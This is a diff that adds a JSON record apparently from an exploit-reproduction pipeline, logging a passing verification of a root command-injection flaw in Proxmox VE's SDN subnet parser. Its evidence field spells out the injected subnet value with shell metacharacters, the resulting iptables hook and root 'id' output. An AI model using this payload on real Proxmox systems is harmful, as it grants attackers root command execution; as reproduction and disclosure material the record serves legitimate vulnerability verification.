@@ -1,0 +1,28 @@
+{
+  "schema": 1,
+  "software": "Proxmox VE SDN (libpve-network-perl)",
+  "version": "1.6.15",
+  "image": {
+    "tag": "pve-network:1.6.15",
+    "digest": "sha256:254905954c9da59214da82f907b06375a6bd4e261828d45d8aff38b74622e507",
+    "role": "repro",
+    "tar_sha256": "a53522f3197da2c5d886b024462c668d2a0acb716db2288663e9b90e6dfbd71f",
+    "tar_bytes": 188617216
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-158251",
+      "title": "Proxmox VE libpve-network-perl 1.6.15 SDN subnet identifier parser mismatch injects shell metacharacters into ifupdown2 SNAT/route hooks (root command execution, CWE-78)",
+      "verdict": "PASS",
+      "evidence": "subnet param \"x';id>pwn_RV_74b7231ef306174573a21661;#-192.0.2.0-24\" accepted (HTTP 200) -> cidr \"x';id>pwn_RV_74b7231ef306174573a21661;#/192.0.2.0\" -> hook \"iptables -t nat -A POSTROUTING -s 'x';id>pwn_RV_74b7231ef306174573a21661;#/192.0.2.0' -o vmbr0 -j MASQUERADE\" -> marker pwn_RV_74b7231ef306174573a21661 content 'uid=0(root) gid=0(root) groups=0(root)'; control with 192.0.2.0/24 created no marker",
+      "poc": "poc/cve-2026-158251.py",
+      "report": "REPORT-CVE-2026-158251.md",
+      "verified_on": "sha256:254905954c9da59214da82f907b06375a6bd4e261828d45d8aff38b74622e507",
+      "verified_at": "2026-12-23T17:48:42Z",
+      "nonce": "RV-74b7231ef306174573a21661",
+      "pcap": "evidence/CVE-2026-158251.pcap",
+      "pcap_sha256": "82b7fba784a18318f8e3d42d7a643e05efebb51d28c1078eb208605118c67deb",
+      "pcap_packets": 76
+    }
+  ]
+}
